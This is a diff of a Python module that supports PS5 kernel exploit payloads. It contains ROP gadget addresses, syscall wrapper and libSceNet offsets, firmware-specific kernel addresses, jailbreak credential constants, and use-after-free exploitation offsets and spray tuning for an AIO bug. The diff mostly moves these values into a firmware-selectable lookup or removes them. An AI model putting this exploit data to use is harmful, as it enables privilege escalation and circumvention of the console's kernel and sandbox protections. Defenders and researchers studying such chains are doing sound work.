@@ -1,132 +1,81 @@
 """ROP chain builder, constants, and utilities for PS5 stage3 payloads."""
 import struct
+from offsets import LC_GADGETS, LK_WRAPPERS, SCENET, KERNEL, get_fw
 
-# ═══════════════════════════════════════════════════════════════════
-# ROP Gadgets — LC-relative (libSceLibcInternal)
-# ═══════════════════════════════════════════════════════════════════
-LC_POP_RDI   = 0x33CA2
-LC_POP_RSI   = 0x3B109
-LC_POP_RDX   = 0x5A7C3
-LC_POP_RAX   = 0x463CE
-LC_POP_RCX   = 0x468F3
-LC_PIVOT     = 0x39B42   # mov rsp,[rdi+0x38]; pop rdi; ret
-LC_STORE     = 0x18267   # mov [rdi], rax; ret
-LC_RET       = 0x33CA3   # bare ret
+KERNEL_OFFSETS = KERNEL
 
-LC_LOAD_RDI    = 0x360F0  # mov rax, [rdi]; ret — indirect load!
-LC_POP_RBX_R14 = 0x3B107  # pop rbx; pop r14; ret — for JOP R8 control
-LC_ADD_RAX_RDI = 0x409F8  # add rax, rdi; ret
-LC_CALL_RAX    = 0x51     # call rax
-LC_JMP_RAX     = 0x92     # jmp rax
+_active_fw = None
 
-# ═══════════════════════════════════════════════════════════════════
-# Syscall wrappers — LK-relative (libkernel_sys.sprx)
-# ═══════════════════════════════════════════════════════════════════
-# sysctlbyname at LK+0x12260: takes 5 args (name, old, oldlenp, new, newlen)
-# Internally sets R8=R14(new) and R9=RBX(newlen) from callee-saved regs
-# before calling sysctl — survives intervening syscalls!
-# R8 (5th arg, newlen) comes from kernel's leftover R8 (usually a large ptr → ≥4)
-LK_SYSCTLBYNAME = 0x12260
+def set_firmware(fw):
+    """Set the active firmware version for all offset lookups.
+    Call once at startup before building any ROP chains."""
+    global _active_fw, _lc, _lk, _sn
+    global LC_POP_RDI, LC_POP_RSI, LC_POP_RDX, LC_POP_RAX, LC_POP_RCX
+    global LC_PIVOT, LC_STORE, LC_RET, LC_LOAD_RDI, LC_POP_RBX_R14
+    global LC_ADD_RAX_RDI, LC_CALL_RAX, LC_JMP_RAX
+    global LK, LK_SYSCTLBYNAME, LK_POP_RBX_R14, LK_KERNEL_DLSYM
+    global N_SENDNOTIF, N_PLT_USLEEP, N_PLT_IOCTL, N_PLT_SOCKETEX
+    global N_PLT_BIND, N_PLT_LISTEN, N_PLT_ACCEPT, N_PLT_READ, N_PLT_MEMCPY
+    global N_PLT_PTHREAD_CREATE, N_PLT_PTHREAD_JOIN
+    global N_SET_SYSCTL, N_GET_SYSCTL
+    global N_OFF_CONN_FD, N_OFF_TMR6, N_OFF_TMR6_HEAD
 
-LK = {
-    'read':              0x0430,
-    'write':             0x0450,
-    'close':             0x0490,
-    'getpid':            0x05B0,
-    'sendmsg':           0x0690,
-    'recvfrom':          0x06D0,
-    'fcntl':             0x0B50,
-    'socket':            0x0BD0,
-    'connect':           0x0BF0,
-    'setsockopt':        0x0CB0,
-    'socketpair':        0x0F30,
-    'sysctl':            0x1170,
-    'mmap':              0x1FB0,
-    'pipe2':             0x34F0,
-    'aio_submit_cmd':    0x32B0,
-    'aio_multi_wait':    0x31F0,
-    'aio_multi_poll':    0x3210,
-    'aio_multi_cancel':  0x3250,
-    'aio_multi_delete':  0x31D0,
-    # Higher-level wrappers that handle R8 (5th arg) internally:
-    # sceKernelAioSubmitReadMultiCommands(reqs, nreqs, priority, ids_out)
-    #   calls aio_submit_cmd(0x1001, reqs, nreqs, priority, ids_out)
-    #   RCX → R8 for ids_out
-    'aio_submit_rm':     0x17620,
-    # sceKernelAioMultiWaitSingle(id_value, outs, timeout_ptr)
-    #   calls aio_multi_wait(&stack_id, 1, outs, 0, timeout_ptr)
-    #   RDX → R8 for timeout_ptr
-    'aio_wait_single':   0x17430,
-    # sceKernelAioSubmitReadCommands(reqs, nreqs, priority, ids_out)
-    #   calls aio_submit_cmd(1, reqs, nreqs, priority, ids_out)
-    'aio_submit_read':   0x175E0,
-    # sysctlbyname(name, old, oldlenp, newp, newlen) — 5 args
-    # Wrapper at 0x12260 in libkernel_sys: saves RCX→R14(newp), R8→RBX(newlen)
-    # then calls __sysctlbyname with strlen(name) + rearranged args.
-    # For reads: newp=RCX=0 → kernel ignores R8/newlen.
-    # For writes: R8=stale but ≥4 (kernel ptr residue) → sufficient.
-    # NOTE: 0x13C60 is from libkernel_web (wobkot) — WRONG for libkernel_sys!
-    'sysctlbyname':      0x12260,
-    # __sysctl(mib, miblen, old, oldlen, new, newlen) — 6 args (raw syscall stub)
-    # R8=new, R9=newlen.  Reads: R8=0 ignored when old!=NULL.
-    '__sysctl':          0x1170,
-    'mmap':              0x1FB0,
-    'jitshm_create':     0x2370,
-    'jitshm_alias':      0x2390,
-    # JOP entry into aio_wait_single, past mov esi,1 / mov rdi,r15.
-    # Code at 0x17468: mov rdx,r14; mov r8,rbx; xor ecx,ecx; call multi_wait
-    # Caller sets: RDI=ids, RSI=nids via pop; RBX=timeout, R14=states via pop_rbx_r14.
-    'aio_wait_jop':      0x17468,
-}
+    _active_fw = fw
+    _lc = get_fw(LC_GADGETS, fw)
+    _lk = get_fw(LK_WRAPPERS, fw)
+    _sn = get_fw(SCENET, fw)
 
-# LK-relative gadget: pop rbx; pop r14; ret (for JOP R8 control)
-LK_POP_RBX_R14 = 0x2F3DF
+    LC_POP_RDI   = _lc['pop_rdi']
+    LC_POP_RSI   = _lc['pop_rsi']
+    LC_POP_RDX   = _lc['pop_rdx']
+    LC_POP_RAX   = _lc['pop_rax']
+    LC_POP_RCX   = _lc['pop_rcx']
+    LC_PIVOT     = _lc['pivot']
+    LC_STORE     = _lc['store']
+    LC_RET       = _lc['ret']
+    LC_LOAD_RDI    = _lc['load_rdi']
+    LC_POP_RBX_R14 = _lc['pop_rbx_r14']
+    LC_ADD_RAX_RDI = _lc['add_rax_rdi']
+    LC_CALL_RAX    = _lc['call_rax']
+    LC_JMP_RAX     = _lc['jmp_rax']
 
-# N-relative (libSceNet PLT)
-N_SENDNOTIF  = 0x17140
-N_PLT_USLEEP = 0x31910
-N_PLT_IOCTL  = 0x317D0
-N_PLT_SOCKETEX = 0x316F0
-N_PLT_BIND   = 0x31700
-N_PLT_LISTEN = 0x31710
-N_PLT_ACCEPT = 0x31720
-N_PLT_READ   = 0x31850
-N_PLT_MEMCPY = 0x31690
-N_PLT_PTHREAD_CREATE = 0x318C0
-N_PLT_PTHREAD_JOIN   = 0x31900
+    LK = dict(_lk)
+    LK_SYSCTLBYNAME = _lk['sysctlbyname']
+    LK_POP_RBX_R14  = _lk['pop_rbx_r14']
+    LK_KERNEL_DLSYM = _lk['kernel_dlsym']
 
-N_SET_SYSCTL = 0x2D070   # SetNetworkSysctlVariable(char *name, uint value) — 2 args!
-N_GET_SYSCTL = 0x2D430   # PrintNetworkSysctlVariable(char *name, uint *type, void **pValue) — 3 args!
+    N_SENDNOTIF  = _sn['sendnotif']
+    N_PLT_USLEEP = _sn['plt_usleep']
+    N_PLT_IOCTL  = _sn['plt_ioctl']
+    N_PLT_SOCKETEX = _sn['plt_socketex']
+    N_PLT_BIND   = _sn['plt_bind']
+    N_PLT_LISTEN = _sn['plt_listen']
+    N_PLT_ACCEPT = _sn['plt_accept']
+    N_PLT_READ   = _sn['plt_read']
+    N_PLT_MEMCPY = _sn['plt_memcpy']
+    N_PLT_PTHREAD_CREATE = _sn['plt_pthread_create']
+    N_PLT_PTHREAD_JOIN   = _sn['plt_pthread_join']
+    N_SET_SYSCTL = _sn['set_sysctl']
+    N_GET_SYSCTL = _sn['get_sysctl']
 
-# LK-relative: sceKernelDlsym(int handle, const char *nid, void **addr_out)
-LK_KERNEL_DLSYM = 0x36900
+    N_OFF_CONN_FD   = _sn['buf_recv'] + 0x1000
+    N_OFF_TMR6      = _sn['timer_mgr']
+    N_OFF_TMR6_HEAD = _sn['timer_mgr'] + 8
 
-# N-relative: stage2 stores TCP conn_fd here
-N_OFF_CONN_FD   = 0x49170 + 0x1000
-
-# N-relative: timer_mgr structure (corrupted by stage2 heap unlink)
-N_OFF_TMR6      = 0x65228  # timer_mgr struct base
-N_OFF_TMR6_HEAD = 0x65230  # timer_mgr head pointer (+8 from base)
+set_firmware('13.20')
 
 # ═══════════════════════════════════════════════════════════════════
 # Kernel structure offsets (universal across PS5 FW)
 # ═══════════════════════════════════════════════════════════════════
 PROC_P_UCRED   = 0x40;  PROC_P_FD     = 0x48
 PROC_P_PID     = 0xBC;  PROC_P_VMSPACE = 0x200
-PROC_P_DYNLIB  = 0x3E8; FILEDESCENT_SZ = 0x30
-FDT_OFILES     = 0x08;  PIPEBUF_SZ     = 0x18
-PIPEBUF_BUFFER = 0x10;  VME_PROT       = 0x64
-VME_START      = 0x20;  VME_END        = 0x28
-VME_LEFT       = 0x10;  VME_RIGHT      = 0x18
+PROC_P_DYNLIB  = 0x3E8
 
 UCRED_CR_UID       = 0x04;  UCRED_CR_RUID      = 0x08
 UCRED_CR_SVUID     = 0x0C;  UCRED_CR_NGROUPS   = 0x10
 UCRED_CR_RGID      = 0x14;  UCRED_CR_SVGID     = 0x18
-UCRED_CR_PRISON    = 0x30;  UCRED_CR_SCEAUTHID = 0x58
+UCRED_CR_PRISON    = 0x30
 UCRED_CR_SCECAPS1  = 0x60;  UCRED_CR_SCECAPS0  = 0x68
-UCRED_CR_SCEATTR0  = 0x83
-
-OID_KIND = 0x1C; OID_ARG1 = 0x20; OID_ENABLED = 0x58
 
 AF_ROUTE = 17; AF_INET = 2; AF_UNIX = 1
 SOCK_RAW = 3; SOCK_STREAM = 1; SOCK_DGRAM = 2
@@ -134,122 +83,12 @@ RTM_VERSION = 5; RTM_GET = 4
 RTA_DST = 0x01; RTA_AUTHOR = 0x40
 FIONBIO = 0x8004667E; PAGE_SIZE = 0x4000
 
-JB_AUTHID = 0x4800000010000011  # NKWebProcess authid — has JIT entitlement
-JB_CAPS   = 0xFFFFFFFFFFFFFFFF
 JB_ATTR   = 0x80
 
 # ═══════════════════════════════════════════════════════════════════
 # AIO constants
 # ═══════════════════════════════════════════════════════════════════
-AIO_REQ_SIZE = 0x28  # sizeof(SceKernelAioRWRequest)
-AIO_WAITER_ENTRY = 0x38  # sizeof per-entry waiter node in kernel
-BATCH_SPRAY_COUNT = 256  # wobkot-style: 256 entries in one aio_submit_read call
-UAF_NREQS = 10    # targets(4) + 6 buffer = 10; extra entries prevent edge instability
-
-# ═══════════════════════════════════════════════════════════════════
-# Firmware-specific kernel offsets
-# ═══════════════════════════════════════════════════════════════════
-KERNEL_OFFSETS = {
-    '3.00':  {'rtmsg2_ret': 0xa1ab8a, 'cpus': 0x256d710, 'ntpadj': 0x186e9f8, 'allproc': 0x333dc58},
-    '3.10':  {'rtmsg2_ret': 0xa1abca, 'cpus': 0x256d710, 'ntpadj': 0x186e9f8, 'allproc': 0x333dc58},
-    '3.20':  {'rtmsg2_ret': 0xa1b08a, 'cpus': 0x256d710, 'ntpadj': 0x186e9f8, 'allproc': 0x333dc58},
-    '4.00':  {'rtmsg2_ret': 0xa48c47, 'cpus': 0x260fd50, 'ntpadj': 0x190f758, 'allproc': 0x33edcb8},
-    '4.02':  {'rtmsg2_ret': 0xa48c97, 'cpus': 0x260fd50, 'ntpadj': 0x190f758, 'allproc': 0x33edcb8},
-    '4.03':  {'rtmsg2_ret': 0xa48d27, 'cpus': 0x260fd50, 'ntpadj': 0x190f758, 'allproc': 0x33edcb8},
-    '4.50':  {'rtmsg2_ret': 0xa48ed7, 'cpus': 0x260fd50, 'ntpadj': 0x190f758, 'allproc': 0x33edcb8},
-    '4.51':  {'rtmsg2_ret': 0xa49307, 'cpus': 0x260fd50, 'ntpadj': 0x190f758, 'allproc': 0x33edcb8},
-    '5.00':  {'rtmsg2_ret': 0xa7884f, 'cpus': 0x273c6e0, 'ntpadj': 0x1a3efb8, 'allproc': 0x355dd00},
-    '5.10':  {'rtmsg2_ret': 0xa78a9f, 'cpus': 0x273c6e0, 'ntpadj': 0x1a3efb8, 'allproc': 0x355dd00},
-    '5.50':  {'rtmsg2_ret': 0xa7988f, 'cpus': 0x273c820, 'ntpadj': 0x1a3efb8, 'allproc': 0x355dd00},
-    '6.00':  {'rtmsg2_ret': 0xa9e7a0, 'cpus': 0x277e4c0, 'ntpadj': 0x1a7f478, 'allproc': 0x34c9d20},
-    '6.02':  {'rtmsg2_ret': 0xa9e780, 'cpus': 0x277e4c0, 'ntpadj': 0x1a7f478, 'allproc': 0x34c9d20},
-    '6.50':  {'rtmsg2_ret': 0xa9eef0, 'cpus': 0x277e4c0, 'ntpadj': 0x1a7f478, 'allproc': 0x34c9d20},
-    '7.00':  {'rtmsg2_ret': 0xa83731, 'cpus': 0x27706c0, 'ntpadj': 0x1a6fe18, 'allproc': 0x34a9d50},
-    '7.20':  {'rtmsg2_ret': 0xa83b81, 'cpus': 0x2770780, 'ntpadj': 0x1a6fed8, 'allproc': 0x34a9d50},
-    '7.40':  {'rtmsg2_ret': 0xa83b81, 'cpus': 0x2770780, 'ntpadj': 0x1a6fed8, 'allproc': 0x34a9d50},
-    '7.60':  {'rtmsg2_ret': 0xa84191, 'cpus': 0x2770800, 'ntpadj': 0x1a6fed8, 'allproc': 0x34a9d50},
-    '8.00':  {'rtmsg2_ret': 0xa9cac5, 'cpus': 0x27914e0, 'ntpadj': 0x1a8ff48, 'allproc': 0x34e5d50},
-    '8.20':  {'rtmsg2_ret': 0xa9dec5, 'cpus': 0x27913a0, 'ntpadj': 0x1a8ff48, 'allproc': 0x34e5d50},
-    '8.40':  {'rtmsg2_ret': 0xa9e155, 'cpus': 0x27913a0, 'ntpadj': 0x1a8ff48, 'allproc': 0x34e5d50},
-    '8.60':  {'rtmsg2_ret': 0xa9e3d5, 'cpus': 0x27913a0, 'ntpadj': 0x1a8ff48, 'allproc': 0x34e5d50},
-    '9.00':  {'rtmsg2_ret': 0xac1451, 'cpus': 0x2787ab0, 'ntpadj': 0x1a588e8, 'allproc': 0x33f5d50},
-    '9.20':  {'rtmsg2_ret': 0xac1471, 'cpus': 0x2787ab0, 'ntpadj': 0x1a588e8, 'allproc': 0x33f5d50},
-    '9.40':  {'rtmsg2_ret': 0xac19e1, 'cpus': 0x2787ab0, 'ntpadj': 0x1a588e8, 'allproc': 0x33f5d50},
-    '9.60':  {'rtmsg2_ret': 0xac1bc1, 'cpus': 0x2787ab0, 'ntpadj': 0x1a588e8, 'allproc': 0x33f5d50},
-    '10.00': {'rtmsg2_ret': 0xadf87f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
-    '10.20': {'rtmsg2_ret': 0xadfa9f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
-    '10.60': {'rtmsg2_ret': 0xadfa7f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
-    '11.00': {'rtmsg2_ret': 0xb52b61, 'cpus': 0x2929e50, 'ntpadj': 0x1af9f18, 'allproc': 0x35a5d70},
-    '11.40': {'rtmsg2_ret': 0xb53751, 'cpus': 0x2929e90, 'ntpadj': 0x1af9f38, 'allproc': 0x35a5d70},
-    '11.60': {'rtmsg2_ret': 0xb53301, 'cpus': 0x2929ed0, 'ntpadj': 0x1af9f38, 'allproc': 0x35a5d70},
-    '12.00': {'rtmsg2_ret': 0xb6ec71, 'cpus': 0x294b400, 'ntpadj': 0x1b1ab78, 'allproc': 0x35d5e00},
-    '12.20': {'rtmsg2_ret': 0xb6eaf1, 'cpus': 0x294b400, 'ntpadj': 0x1b1ab78, 'allproc': 0x35d5e00},
-    '12.60': {'rtmsg2_ret': 0xb6eb51, 'cpus': 0x294b400, 'ntpadj': 0x1b1ab78, 'allproc': 0x35d5e00},
-    '13.00': {'rtmsg2_ret': 0xad8582, 'cpus': 0x28bec80, 'ntpadj': 0x1a8ba78, 'allproc': 0x3575e00},
-    '13.20': {'rtmsg2_ret': 0xad8790, 'cpus': 0x28bec80, 'ntpadj': 0x1a8ba78, 'allproc': 0x3575e00, 'proc0': 0x3574e78},
-    '13.40': {'rtmsg2_ret': 0xad8aa0, 'cpus': 0x28bee80, 'ntpadj': 0x1a8bab8, 'allproc': 0x3579e80},
-    '13.60': {'rtmsg2_ret': 0xae2da0, 'cpus': 0x28cef60, 'ntpadj': 0x1a9bab8, 'allproc': 0x3589e80},
-}
-
-# ═══════════════════════════════════════════════════════════════════
-# Relapse (AIO multi-wait mode-0 UAF) kernel offsets
-# Source: wobkot relapse offsets/*.js (window.KRW blocks)
-# ═══════════════════════════════════════════════════════════════════
-RELAPSE_OFFSETS = {
-    '13.20': {
-        'oid_original_kind': 0x80048002, 'oid_writable_kind': 0x7F048002,
-        'oid_a': {'kind': 0x028BEC9C, 'kindByte3': 0x028BEC9F, 'arg1': 0x028BECA0,
-                  'arg1Byte1': 0x028BECA1, 'arg1Value': 0x028BEC78, 'deadSink': 0x028BECA8},
-        'oid_b': {'kind': 0x028BEB74, 'kindByte3': 0x028BEB77, 'arg1': 0x028BEB78,
-                  'arg1Value': 0x028BEA90, 'visible': 0x028BEBB0},
-        'oid_c': {'kind': 0x02BE196C, 'arg1': 0x02BE1970, 'arg1Value': 0x03D5E73C, 'mib': [9, 8]},
-        'walk_counter': 0x03D5E738, 'walk_counter_mib': [9, 7],
-        'node_mutex': 0x01A8BA78,
-        'rodata_probe': 0x01367C97, 'rodata_text': b'_aio_submit_cmd\x00',
-        'rootvnode': 0x03DE3510, 'security_flags': 0x01A49064,
-        'proc_aio_info': 0x0C48,
-        'aio_group': {'num': 0x00, 'state': 0x08, 'waiters': 0x50},
-        'aio_id_table': {'pages': 0x220, 'slot_stride': 0x30, 'entry_type': 0x160},
-        'pipe': {'count': 0x00, 'in_': 0x04, 'out': 0x08, 'size': 0x0C,
-                 'buffer': 0x10, 'pair': 0xE8, 'default_size': 0x4000},
-        'filedesc': {'files': 0x00, 'cdir': 0x08, 'rdir': 0x10, 'jdir': 0x18},
-        'fdt': {'nfiles': 0x00, 'ofiles': 0x08, 'stride': 0x30, 'data': 0x00},
-        'dynlib': {'syscall_start': 0xF0, 'syscall_end': 0xF8, 'status': 0x140,
-                   'eboot': 0x00, 'segments': 0x40, 'seg_addr': 0x08, 'seg_size': 0x10},
-    },
-    '13.40': {
-        'oid_original_kind': 0x80048002, 'oid_writable_kind': 0x7F048002,
-        'oid_a': {'kind': 0x028BEE9C, 'kindByte3': 0x028BEE9F, 'arg1': 0x028BEEA0,
-                  'arg1Byte1': 0x028BEEA1, 'arg1Value': 0x028BEE78, 'deadSink': 0x028BEEA8},
-        'oid_b': {'kind': 0x028BED74, 'kindByte3': 0x028BED77, 'arg1': 0x028BED78,
-                  'arg1Value': 0x028BEC90, 'visible': 0x028BEDB0},
-        'oid_c': {'kind': 0x02BE1B6C, 'arg1': 0x02BE1B70, 'arg1Value': 0x03D6273C, 'mib': [9, 8]},
-        'walk_counter': 0x03D62738, 'walk_counter_mib': [9, 7],
-        'node_mutex': 0x01A8BAB8,
-        'rodata_probe': 0x01367A24, 'rodata_text': b'_aio_submit_cmd\x00',
-        'rootvnode': 0x03DE7510, 'security_flags': 0x01A49064,
-        'proc_aio_info': 0x0C48,
-        'aio_group': {'num': 0x00, 'state': 0x08, 'waiters': 0x50},
-        'aio_id_table': {'pages': 0x220, 'slot_stride': 0x30, 'entry_type': 0x160},
-        'pipe': {'count': 0x00, 'in_': 0x04, 'out': 0x08, 'size': 0x0C,
-                 'buffer': 0x10, 'pair': 0xE8, 'default_size': 0x4000},
-        'filedesc': {'files': 0x00, 'cdir': 0x08, 'rdir': 0x10, 'jdir': 0x18},
-        'fdt': {'nfiles': 0x00, 'ofiles': 0x08, 'stride': 0x30, 'data': 0x00},
-        'dynlib': {'syscall_start': 0xF0, 'syscall_end': 0xF8, 'status': 0x140,
-                   'eboot': 0x00, 'segments': 0x40, 'seg_addr': 0x08, 'seg_size': 0x10},
-    },
-}
-
-# Relapse tuning (matches wobkot/BD-JB defaults)
-RELAPSE_TUNE = {
-    'waiters': 10,
-    'requests': 13,
-    'churn_before': 32,
-    'churn_after': 256,
-    'sprays': 64,
-    'worker_blockers': 24,
-    'wait_timeout_us': 10000,
-}
+AIO_REQ_SIZE = 0x28
 
 
 # ═══════════════════════════════════════════════════════════════════
